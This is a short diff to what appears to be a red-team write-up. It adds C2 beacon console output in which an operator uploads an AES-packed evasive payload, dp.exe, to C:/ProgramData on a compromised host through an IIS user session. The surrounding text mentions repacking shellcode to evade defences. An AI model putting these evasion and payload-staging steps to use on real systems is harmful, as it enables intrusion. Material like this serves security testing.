@@ -479,6 +479,19 @@ https://kairos-sec.com
 
 Then use this new shellcode to repack it into an exe and apply AES encryption
 
+```python
++-------------------------------------------------------------------------------------+
+
+[27/12 19:40:32] ethan [4a821ddd] beacon > upload ~/hsm/evasive/kairos_evader/dp.exe C:/ProgramData/dp.exe
+[27/12 19:40:32] [*] Task: upload file
+[27/12 19:40:37] [*] Agent called server, sent [2.42 Mb]
+[27/12 19:40:39] [+] File successfully uploaded
+
++--- Task [4a821ddd] closed ----------------------------------------------------------+
+```
+
+Then using my session as the IIS user i can upload the file
+
 
 
 
